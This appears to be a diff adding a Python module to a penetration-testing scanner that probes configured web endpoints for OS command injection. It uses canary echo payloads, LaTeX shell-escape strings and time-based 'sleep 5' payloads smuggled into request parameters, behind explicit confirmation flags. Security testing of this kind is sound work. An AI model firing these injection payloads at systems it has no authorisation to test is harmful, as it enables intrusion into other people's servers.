@@ -1,0 +1,187 @@
+#!/usr/bin/env python3
+"""command_injection.py - safe canary checks for OS command injection.
+
+Proves injection by making the server echo a unique marker, not by running a
+destructive command. Time-based checks are used only as a fallback.
+
+Config (--cmd-injection cmd.json):
+
+{
+  "confirm": true,
+  "allow_payload": true,
+  "allow_state_change": false,
+  "endpoints": [
+    {"method": "GET", "path": "/ping", "param": "host"},
+    {"method": "POST", "path": "/api/convert", "param": "name",
+     "transport": "json"}
+  ],
+  "latex": false
+}
+"""
+import json
+import secrets
+import time
+from typing import List
+from urllib.parse import parse_qsl, urlencode, urljoin, urlparse, urlunparse
+
+import requests
+
+try:
+    from modules._differential import probe_reachable, unreachable_report
+except ImportError:  # direct execution from modules/
+    from _differential import probe_reachable, unreachable_report
+
+requests.packages.urllib3.disable_warnings()
+FINDINGS = []
+_SEEN = set()
+
+
+def finding(severity, title, url, detail="", evidence="", request=None,
+            response=None, confidence="confirmed"):
+    key = (title, url)
+    if key in _SEEN:
+        return None
+    _SEEN.add(key)
+    f = {"module": "cmd_injection", "severity": severity, "title": title,
+         "url": url, "detail": detail, "evidence": (evidence or "")[:400],
+         "confidence": confidence}
+    if request:
+        f["request"] = request
+    if response:
+        f["response"] = response
+    FINDINGS.append(f)
+    print(f"\033[1;31m[{severity}]\033[0m {title} :: {detail}", flush=True)
+    return f
+
+
+def _with_param(url, name, value):
+    parsed = urlparse(url)
+    query = dict(parse_qsl(parsed.query, keep_blank_values=True))
+    query[name] = value
+    return urlunparse(parsed._replace(query=urlencode(query)))
+
+
+def _request(session, endpoint, base, param, value, transport):
+    method = str(endpoint.get("method") or "GET").upper()
+    path = str(endpoint.get("path") or "/")
+    url = path if path.startswith(("http://", "https://")) else urljoin(base, path)
+    headers = dict(endpoint.get("headers") or {})
+    if method == "GET":
+        return session.get(_with_param(url, param, value), headers=headers,
+                           timeout=20, verify=False), url, method
+    if transport == "json":
+        return session.request(method, url, json={param: value},
+                               headers=headers, timeout=20, verify=False), url, method
+    return session.request(method, url, data={param: value},
+                           headers=headers, timeout=20, verify=False), url, method
+
+
+def payloads(marker, latex=False):
+    out = [
+        (f";echo {marker}", "semicolon echo"),
+        (f"|echo {marker}", "pipe echo"),
+        (f"&& echo {marker}", "and echo"),
+        (f"|| echo {marker}", "or echo"),
+        (f"`echo {marker}`", "backtick echo"),
+        (f"$(echo {marker})", "dollar echo"),
+        (f"%0aecho {marker}", "newline echo"),
+        (f";printf {marker}", "semicolon printf"),
+    ]
+    if latex:
+        out += [
+            (f'\\input{{|"echo {marker}"}}', "latex input pipe"),
+            (f"\\write18{{echo {marker}}}", "latex write18"),
+        ]
+    return out
+
+
+def run(targets: List[str], cmd_injection: str = None, auth_token: str = None):
+    if not cmd_injection:
+        print("[SKIP] cmd_injection: no --cmd-injection config", flush=True)
+        return []
+    try:
+        cfg = json.load(open(cmd_injection))
+    except Exception as exc:  # noqa: BLE001
+        print(f"[ERROR] cmd_injection: cannot read config: {exc}", flush=True)
+        return []
+    if cfg.get("confirm") is not True or cfg.get("allow_payload") is not True:
+        print("[REFUSE] cmd_injection: confirm and allow_payload must be true",
+              flush=True)
+        return []
+    endpoints = cfg.get("endpoints") or []
+    if not endpoints:
+        print("[REFUSE] cmd_injection: endpoints list is required", flush=True)
+        return []
+    latex = cfg.get("latex") is True
+
+    session = requests.Session()
+    session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
+    if auth_token:
+        session.headers["Authorization"] = f"Bearer {auth_token}"
+
+    for base in targets:
+        ok, why = probe_reachable(session, base)
+        if not ok:
+            unreachable_report(__name__, base, why)
+            continue
+        for endpoint in endpoints:
+            method = str(endpoint.get("method") or "GET").upper()
+            if method not in ("GET", "HEAD", "POST", "PUT", "PATCH"):
+                continue
+            if method not in ("GET", "HEAD") and cfg.get("allow_state_change") is not True:
+                print(f"[skip] cmd_injection: {method} needs allow_state_change",
+                      flush=True)
+                continue
+            param = str(endpoint.get("param") or "cmd")
+            transport = str(endpoint.get("transport") or "query").lower()
+            marker = "rce" + secrets.token_hex(4)
+            baseline, url, _ = _request(session, endpoint, base, param, "test",
+                                        transport)
+            if not baseline:
+                continue
+            base_time = time.monotonic()
+            base_resp, _, _ = _request(session, endpoint, base, param,
+                                       "127.0.0.1", transport)
+            base_elapsed = time.monotonic() - base_time
+            base_text = base_resp.text if base_resp else ""
+
+            for payload, label in payloads(marker, latex):
+                resp, _, _ = _request(session, endpoint, base, param, payload,
+                                      transport)
+                if not resp:
+                    continue
+                text = resp.text or ""
+                if marker in text and marker not in base_text:
+                    finding(
+                        "CRITICAL",
+                        f"OS command injection ({label})", url,
+                        "command output marker reflected in the response",
+                        text[:350],
+                        request={"method": method, "url": url},
+                        response={"status": resp.status_code,
+                                  "excerpt": text[:300]})
+                    break
+
+            # Time-based fallback using the same endpoint.
+            for payload in (f";sleep 5", f"|sleep 5", f"$(sleep 5)"):
+                start = time.monotonic()
+                resp, _, _ = _request(session, endpoint, base, param, payload,
+                                      transport)
+                elapsed = time.monotonic() - start
+                if elapsed >= 4.5 and elapsed - base_elapsed >= 3.5:
+                    finding(
+                        "HIGH",
+                        "Blind command injection (time-based)", url,
+                        f"{payload} delayed the response by {elapsed:.1f}s "
+                        f"over a {base_elapsed:.1f}s baseline",
+                        getattr(resp, "text", "")[:250],
+                        request={"method": method, "url": url},
+                        response={"status": getattr(resp, "status_code", None)},
+                        confidence="candidate")
+                    break
+    return FINDINGS
+
+
+if __name__ == "__main__":
+    import sys
+    print(run(sys.argv[1:]))
